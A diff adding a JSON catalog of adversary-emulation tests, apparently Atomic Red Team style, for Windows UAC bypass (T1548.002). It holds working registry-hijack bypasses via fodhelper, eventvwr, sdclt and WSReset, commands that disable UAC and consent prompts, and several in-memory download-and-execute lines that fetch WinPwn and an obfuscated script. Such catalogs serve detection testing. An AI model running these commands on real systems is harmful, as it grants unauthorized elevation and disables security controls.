@@ -1,0 +1,169 @@
+{
+  "ID": "T1548.002",
+  "Title": "Abuse Elevation Control Mechanism: Bypass User Account Control",
+  "Description": "Adversaries bypass or disable Windows User Account Control through registry manipulation, auto-elevating binaries, or known UACME techniques in order to execute code with elevated privileges without triggering a consent prompt.",
+  "atomic_tests": [
+    {
+      "title": "Bypass UAC using Event Viewer (cmd)",
+      "auto_generated_guid": "5073adf8-9a50-4bd9-b298-a9bd2ead8af9",
+      "description": "Hijacks the mscfile registry handler and launches Event Viewer to execute a binary with elevated privileges.",
+      "command": "reg.exe add hkcu\\software\\classes\\mscfile\\shell\\open\\command /ve /d \"#{executable_binary}\" /f\ncmd.exe /c eventvwr.msc\n"
+    },
+    {
+      "title": "Bypass UAC using Event Viewer (PowerShell)",
+      "auto_generated_guid": "a6ce9acf-842a-4af6-8f79-539be7608e2b",
+      "description": "Uses PowerShell to hijack the mscfile registry handler and launch Event Viewer to execute a binary with elevated privileges.",
+      "command": "New-Item \"HKCU:\\software\\classes\\mscfile\\shell\\open\\command\" -Force\nSet-ItemProperty \"HKCU:\\software\\classes\\mscfile\\shell\\open\\command\" -Name \"(default)\" -Value \"#{executable_binary}\" -Force\nStart-Process \"C:\\Windows\\System32\\eventvwr.msc\"\n"
+    },
+    {
+      "title": "Bypass UAC using Fodhelper",
+      "auto_generated_guid": "58f641ea-12e3-499a-b684-44dee46bd182",
+      "description": "Hijacks the ms-settings registry handler with a DelegateExecute value and launches fodhelper.exe to execute a binary with elevated privileges.",
+      "command": "reg.exe add hkcu\\software\\classes\\ms-settings\\shell\\open\\command /ve /d \"#{executable_binary}\" /f\nreg.exe add hkcu\\software\\classes\\ms-settings\\shell\\open\\command /v \"DelegateExecute\" /f\nfodhelper.exe\n"
+    },
+    {
+      "title": "Bypass UAC using Fodhelper - PowerShell",
+      "auto_generated_guid": "3f627297-6c38-4e7d-a278-fc2563eaaeaa",
+      "description": "Uses PowerShell to hijack the ms-settings registry handler with a DelegateExecute value and launch fodhelper.exe to execute a binary with elevated privileges.",
+      "command": "New-Item \"HKCU:\\software\\classes\\ms-settings\\shell\\open\\command\" -Force\nNew-ItemProperty \"HKCU:\\software\\classes\\ms-settings\\shell\\open\\command\" -Name \"DelegateExecute\" -Value \"\" -Force\nSet-ItemProperty \"HKCU:\\software\\classes\\ms-settings\\shell\\open\\command\" -Name \"(default)\" -Value \"#{executable_binary}\" -Force\nStart-Process \"C:\\Windows\\System32\\fodhelper.exe\"\n"
+    },
+    {
+      "title": "Bypass UAC using ComputerDefaults (PowerShell)",
+      "auto_generated_guid": "3c51abf2-44bf-42d8-9111-dc96ff66750f",
+      "description": "Uses PowerShell to hijack the ms-settings registry handler with a DelegateExecute value and launch ComputerDefaults.exe to execute a binary with elevated privileges.",
+      "command": "New-Item \"HKCU:\\software\\classes\\ms-settings\\shell\\open\\command\" -Force\nNew-ItemProperty \"HKCU:\\software\\classes\\ms-settings\\shell\\open\\command\" -Name \"DelegateExecute\" -Value \"\" -Force\nSet-ItemProperty \"HKCU:\\software\\classes\\ms-settings\\shell\\open\\command\" -Name \"(default)\" -Value \"#{executable_binary}\" -Force\nStart-Process \"C:\\Windows\\System32\\ComputerDefaults.exe\"\n"
+    },
+    {
+      "title": "Bypass UAC by Mocking Trusted Directories",
+      "auto_generated_guid": "f7a35090-6f7f-4f64-bb47-d657bf5b10c1",
+      "description": "Creates a fake trusted directory with a trailing space and copies/links a binary into it to attempt a UAC bypass via path mocking.",
+      "command": "mkdir \"\\\\?\\C:\\Windows \\System32\\\"\ncopy \"#{executable_binary}\" \"\\\\?\\C:\\Windows \\System32\\mmc.exe\"\nmklink c:\\testbypass.exe \"\\\\?\\C:\\Windows \\System32\\mmc.exe\"\n"
+    },
+    {
+      "title": "Bypass UAC using sdclt DelegateExecute",
+      "auto_generated_guid": "3be891eb-4608-4173-87e8-78b494c029b7",
+      "description": "Creates a fileless registry-only DelegateExecute hijack under Folder shell open command and launches sdclt.exe to spawn an elevated process.",
+      "command": "New-Item -Force -Path \"HKCU:\\Software\\Classes\\Folder\\shell\\open\\command\" -Value '#{command_to_execute}'\nNew-ItemProperty -Force -Path \"HKCU:\\Software\\Classes\\Folder\\shell\\open\\command\" -Name \"DelegateExecute\"\nStart-Process -FilePath $env:windir\\system32\\sdclt.exe\nStart-Sleep -s 3\n"
+    },
+    {
+      "title": "Disable UAC using reg.exe",
+      "auto_generated_guid": "9e8af564-53ec-407e-aaa8-3cb20c3af7f9",
+      "description": "Sets the EnableLUA registry value to 0 to disable User Account Control system-wide.",
+      "command": "reg.exe ADD HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Policies\\System /v EnableLUA /t REG_DWORD /d 0 /f\n"
+    },
+    {
+      "title": "Bypass UAC using SilentCleanup task",
+      "auto_generated_guid": "28104f8a-4ff1-4582-bcf6-699dce156608",
+      "description": "Runs a batch file that abuses the auto-elevated SilentCleanup scheduled task to execute a command with administrator privileges without a UAC prompt.",
+      "command": "\"#{file_path}\"\n"
+    },
+    {
+      "title": "UACME Bypass Method 23",
+      "auto_generated_guid": "8ceab7a2-563a-47d2-b5ba-0995211128d7",
+      "description": "Runs the UACME tool's method 23, a DLL hijack against pkgmgr.exe via DismCore.dll (IFileOperation/UacMethodDISM), to bypass UAC.",
+      "command": "\"#{uacme_exe}\"\n"
+    },
+    {
+      "title": "UACME Bypass Method 31",
+      "auto_generated_guid": "b0f76240-9f33-4d34-90e8-3a7d501beb15",
+      "description": "Runs the UACME tool's method 31, a Shell API registry manipulation against sdclt.exe (UacMethodShellSdclt), to bypass UAC.",
+      "command": "\"#{uacme_exe}\"\n"
+    },
+    {
+      "title": "UACME Bypass Method 33",
+      "auto_generated_guid": "e514bb03-f71c-4b22-9092-9f961ec6fb03",
+      "description": "Runs the UACME tool's method 33, a Shell API registry manipulation against fodhelper.exe (UacMethodMsSettings2), to bypass UAC.",
+      "command": "\"#{uacme_exe}\"\n"
+    },
+    {
+      "title": "UACME Bypass Method 34",
+      "auto_generated_guid": "695b2dac-423e-448e-b6ef-5b88e93011d6",
+      "description": "Runs the UACME tool's method 34, an environment-variable-expansion attack on svchost.exe via schtasks.exe (UacMethodDiskSilentCleanup), to bypass UAC.",
+      "command": "\"#{uacme_exe}\"\n"
+    },
+    {
+      "title": "UACME Bypass Method 39",
+      "auto_generated_guid": "56163687-081f-47da-bb9c-7b231c5585cf",
+      "description": "Runs the UACME tool's method 39, a .NET code profiler DLL hijack against mmc.exe (UacMethodCorProfiler), to bypass UAC.",
+      "command": "\"#{uacme_exe}\"\n"
+    },
+    {
+      "title": "UACME Bypass Method 56",
+      "auto_generated_guid": "235ec031-cd2d-465d-a7ae-68bab281e80e",
+      "description": "Runs the UACME tool's method 56, a Shell API registry manipulation against WSReset.exe (UacMethodShellWSReset), to bypass UAC.",
+      "command": "\"#{uacme_exe}\"\n"
+    },
+    {
+      "title": "UACME Bypass Method 59",
+      "auto_generated_guid": "dfb1b667-4bb8-4a63-a85e-29936ea75f29",
+      "description": "Runs the UACME tool's method 59, an AppInfo ALPC technique using RAiLaunchAdminProcess and DebugObject (UacMethodDebugObject), to bypass UAC.",
+      "command": "\"#{uacme_exe}\"\n"
+    },
+    {
+      "title": "UACME Bypass Method 61",
+      "auto_generated_guid": "7825b576-744c-4555-856d-caf3460dc236",
+      "description": "Runs the UACME tool's method 61, a Shell API registry manipulation against slui.exe/changepk.exe (UacMethodDebugObject), to bypass UAC.",
+      "command": "\"#{uacme_exe}\"\n"
+    },
+    {
+      "title": "WinPwn - UAC Magic",
+      "auto_generated_guid": "964d8bf8-37bc-4fd3-ba36-ad13761ebbcc",
+      "description": "Downloads and executes the WinPwn script in memory, then runs its UACBypass function using the magic technique to launch cmd.exe elevated.",
+      "command": "iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1')\nUACBypass -noninteractive -command \"C:\\windows\\system32\\cmd.exe\" -technique magic"
+    },
+    {
+      "title": "WinPwn - UAC Bypass ccmstp technique",
+      "auto_generated_guid": "f3c145f9-3c8d-422c-bd99-296a17a8f567",
+      "description": "Downloads and executes the WinPwn script in memory, then runs its UACBypass function using the ccmstp technique to launch calc.exe elevated.",
+      "command": "iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1')\nUACBypass -noninteractive -command \"C:\\windows\\system32\\calc.exe\" -technique ccmstp"
+    },
+    {
+      "title": "WinPwn - UAC Bypass DiskCleanup technique",
+      "auto_generated_guid": "1ed67900-66cd-4b09-b546-2a0ef4431a0c",
+      "description": "Downloads and executes the WinPwn script in memory, then runs its UACBypass function using the DiskCleanup technique to launch cmd.exe elevated.",
+      "command": "iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1')\nUACBypass -noninteractive -command \"C:\\windows\\system32\\cmd.exe\" -technique DiskCleanup"
+    },
+    {
+      "title": "WinPwn - UAC Bypass DccwBypassUAC technique",
+      "auto_generated_guid": "2b61977b-ae2d-4ae4-89cb-5c36c89586be",
+      "description": "Downloads and executes a remote obfuscated PowerShell script implementing the DccwBypassUAC technique to bypass UAC.",
+      "command": "iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/obfuscatedps/dccuac.ps1')"
+    },
+    {
+      "title": "Disable UAC admin consent prompt via ConsentPromptBehaviorAdmin registry key",
+      "auto_generated_guid": "251c5936-569f-42f4-9ac2-87a173b9e9b8",
+      "description": "Saves the current value and sets ConsentPromptBehaviorAdmin to 0 to suppress the UAC consent prompt for administrators.",
+      "command": "$orgValue =(Get-ItemProperty HKLM:\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Policies\\System -Name ConsentPromptBehaviorAdmin).ConsentPromptBehaviorAdmin\nSet-ItemProperty HKLM:\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Policies\\System -Name ConsentPromptBehaviorAdmin -Value 0 -Type Dword -Force"
+    },
+    {
+      "title": "UAC Bypass with WSReset Registry Modification",
+      "auto_generated_guid": "3b96673f-9c92-40f1-8a3e-ca060846f8d9",
+      "description": "Creates a DelegateExecute registry hijack under a Microsoft Store AppX ProgID and launches WSReset.exe to trigger the hijacked command elevated.",
+      "command": "New-Item #{commandpath} -Force | Out-Null\nNew-ItemProperty -Path #{commandpath} -Name \"DelegateExecute\" -Value \"\" -Force | Out-Null\nSet-ItemProperty -Path #{commandpath} -Name \"(default)\" -Value \"#{commandtorun}\" -Force -ErrorAction SilentlyContinue | Out-Null\n$Process = Start-Process -FilePath \"C:\\Windows\\System32\\WSReset.exe\" -WindowStyle Hidden"
+    },
+    {
+      "title": "Disable UAC - Switch to the secure desktop when prompting for elevation via registry key",
+      "auto_generated_guid": "85f3a526-4cfa-4fe7-98c1-dea99be025c7",
+      "description": "Sets the PromptOnSecureDesktop registry value to 0 to disable the secure desktop for UAC elevation prompts.",
+      "command": "Set-ItemProperty HKLM:\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Policies\\System -Name PromptOnSecureDesktop -Value 0 -Type Dword -Force"
+    },
+    {
+      "title": "Disable UAC notification via registry keys",
+      "auto_generated_guid": "160a7c77-b00e-4111-9e45-7c2a44eda3fd",
+      "description": "Sets the UACDisableNotify registry value to 1 to disable UAC notifications, mimicking BlotchyQuasar RAT defense evasion behavior.",
+      "command": "reg add \"HKLM\\SOFTWARE\\Microsoft\\Security Center\" /v UACDisableNotify /t REG_DWORD /d 1 /f\n"
+    },
+    {
+      "title": "Disable ConsentPromptBehaviorAdmin via registry keys",
+      "auto_generated_guid": "a768aaa2-2442-475c-8990-69cf33af0f4e",
+      "description": "Sets ConsentPromptBehaviorAdmin to 0 via reg.exe so elevated actions by administrators proceed automatically without a UAC prompt.",
+      "command": "reg add \"HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Policies\\System\" /v ConsentPromptBehaviorAdmin /t REG_DWORD /d 0 /f\n"
+    },
+    {
+      "title": "UAC bypassed by Utilizing ProgIDs registry.",
+      "auto_generated_guid": "b6f4645c-34ea-4c7c-98f2-d5a2747efb08",
+      "description": "Creates a custom ProgID registry entry and redirects the ms-settings CurVer to it, then launches fodhelper.exe to trigger calc.exe elevated, mimicking ValleyRAT.",
+      "command": "reg add \"HKEY_CURRENT_USER\\Software\\Classes\\.pwn\\Shell\\Open\\command\" /ve /d \"C:\\Windows\\System32\\calc.exe\" /f\n\nreg add \"HKEY_CURRENT_USER\\Software\\Classes\\ms-settings\\CurVer\" /ve /d \".pwn\" /f\n\necho Triggering fodhelper.exe for potential privilege escalation...\nstart fodhelper.exe\n"
+    }
+  ]
+}
